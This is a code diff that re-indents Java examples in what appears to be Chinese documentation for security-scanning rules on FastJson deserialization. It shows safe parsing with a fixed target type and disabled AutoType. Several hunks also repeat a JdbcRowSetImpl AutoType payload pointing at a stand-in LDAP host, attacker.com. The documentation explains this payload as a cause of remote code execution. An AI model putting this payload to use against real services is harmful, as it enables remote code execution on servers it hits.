@@ -128,12 +128,12 @@ alert $config for {
 import com.alibaba.fastjson.JSON;
 import com.example.YourObject;
 public class SafeFastjsonDemo {
-public static void main(String[] args) {
-String jsonString = "{\"name\":\"test\",\"age\":18}";
-// 指定目标类型反序列化
-YourObject obj = JSON.parseObject(jsonString, YourObject.class);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "{\"name\":\"test\",\"age\":18}";
+        // 指定目标类型反序列化
+        YourObject obj = JSON.parseObject(jsonString, YourObject.class);
+        System.out.println(obj);
+    }
 }
 ```
 3. **禁用 AutoType**
@@ -142,12 +142,12 @@ System.out.println(obj);
 import com.alibaba.fastjson.JSON;
 import com.alibaba.fastjson.parser.Feature;
 public class DisableAutoTypeDemo {
-public static void main(String[] args) {
-String jsonString = "..."; // 用户输入
-// 在解析时禁用 AutoType
-Object obj = JSON.parseObject(jsonString, Object.class, Feature.DisableAutoType);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "..."; // 用户输入
+        // 在解析时禁用 AutoType
+        Object obj = JSON.parseObject(jsonString, Object.class, Feature.DisableAutoType);
+        System.out.println(obj);
+    }
 }
 ```
 4. **对输入的 JSON 进行严格验证**
@@ -166,12 +166,12 @@ FastJson 是一个流行的 Java 库，用于将 Java 对象转换为 JSON 格�
 ```java
 import com.alibaba.fastjson.JSON;
 public class UnsafeFastjsonDemo {
-public static void main(String[] args) {
-String jsonString = "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker.com:1389/evil\",\"autoCommit\":true}";
-// 直接解析用户输入的JSON字符串
-Object obj = JSON.parse(jsonString);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker.com:1389/evil\",\"autoCommit\":true}";
+        // 直接解析用户输入的JSON字符串
+        Object obj = JSON.parse(jsonString);
+        System.out.println(obj);
+    }
 }
 ```
 攻击者可以构造包含恶意 `@type` 字段的 JSON 字符串，例如指向 JNDI Datasource 实现类，通过 LDAP 或 RMI 调用远程恶意类，最终导致代码执行。
@@ -219,12 +219,12 @@ alert $parseObjectCall for {
 import com.alibaba.fastjson.JSON;
 import com.example.YourObject;
 public class SafeFastjsonDemo {
-public static void main(String[] args) {
-String jsonString = "{\"name\":\"test\",\"age\":18}";
-// 指定目标类型反序列化
-YourObject obj = JSON.parseObject(jsonString, YourObject.class);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "{\"name\":\"test\",\"age\":18}";
+        // 指定目标类型反序列化
+        YourObject obj = JSON.parseObject(jsonString, YourObject.class);
+        System.out.println(obj);
+    }
 }
 ```
 3. **禁用 AutoType**
@@ -233,12 +233,12 @@ System.out.println(obj);
 import com.alibaba.fastjson.JSON;
 import com.alibaba.fastjson.parser.Feature;
 public class DisableAutoTypeDemo {
-public static void main(String[] args) {
-String jsonString = "..."; // 用户输入
-// 在解析时禁用 AutoType
-Object obj = JSON.parseObject(jsonString, Object.class, Feature.DisableAutoType);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "..."; // 用户输入
+        // 在解析时禁用 AutoType
+        Object obj = JSON.parseObject(jsonString, Object.class, Feature.DisableAutoType);
+        System.out.println(obj);
+    }
 }
 ```
 4. **对输入的 JSON 进行严格验证**
@@ -257,12 +257,12 @@ FastJson 是一个流行的 Java 库，用于将 Java 对象转换为 JSON 格�
 ```java
 import com.alibaba.fastjson.JSON;
 public class UnsafeFastjsonDemo {
-public static void main(String[] args) {
-String jsonString = "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker.com:1389/evil\",\"autoCommit\":true}";
-// 直接解析用户输入的JSON字符串
-Object obj = JSON.parse(jsonString);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker.com:1389/evil\",\"autoCommit\":true}";
+        // 直接解析用户输入的JSON字符串
+        Object obj = JSON.parse(jsonString);
+        System.out.println(obj);
+    }
 }
 ```
 攻击者可以构造包含恶意 `@type` 字段的 JSON 字符串，例如指向 JNDI Datasource 实现类，通过 LDAP 或 RMI 调用远程恶意类，最终导致代码执行。
@@ -298,12 +298,12 @@ FastJson 是一个流行的 Java 库，用于将 Java 对象转换为 JSON 格�
 ```java
 import com.alibaba.fastjson.JSON;
 public class UnsafeFastjsonDemo {
-public static void main(String[] args) {
-String jsonString = "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker.com:1389/evil\",\"autoCommit\":true}";
-// 直接解析用户输入的JSON字符串
-Object obj = JSON.parse(jsonString);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\",\"dataSourceName\":\"ldap://attacker.com:1389/evil\",\"autoCommit\":true}";
+        // 直接解析用户输入的JSON字符串
+        Object obj = JSON.parse(jsonString);
+        System.out.println(obj);
+    }
 }
 ```
 攻击者可以构造包含恶意 `@type` 字段的 JSON 字符串，例如指向 JNDI Datasource 实现类，通过 LDAP 或 RMI 调用远程恶意类，最终导致代码执行。
@@ -342,12 +342,12 @@ DESC
 import com.alibaba.fastjson.JSON;
 import com.example.YourObject;
 public class SafeFastjsonDemo {
-public static void main(String[] args) {
-String jsonString = "{\"name\":\"test\",\"age\":18}";
-// 指定目标类型反序列化
-YourObject obj = JSON.parseObject(jsonString, YourObject.class);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "{\"name\":\"test\",\"age\":18}";
+        // 指定目标类型反序列化
+        YourObject obj = JSON.parseObject(jsonString, YourObject.class);
+        System.out.println(obj);
+    }
 }
 ```
 3. **禁用 AutoType**
@@ -356,12 +356,12 @@ System.out.println(obj);
 import com.alibaba.fastjson.JSON;
 import com.alibaba.fastjson.parser.Feature;
 public class DisableAutoTypeDemo {
-public static void main(String[] args) {
-String jsonString = "..."; // 用户输入
-// 在解析时禁用 AutoType
-Object obj = JSON.parseObject(jsonString, Object.class, Feature.DisableAutoType);
-System.out.println(obj);
-}
+    public static void main(String[] args) {
+        String jsonString = "..."; // 用户输入
+        // 在解析时禁用 AutoType
+        Object obj = JSON.parseObject(jsonString, Object.class, Feature.DisableAutoType);
+        System.out.println(obj);
+    }
 }
 ```
 4. **对输入的 JSON 进行严格验证**
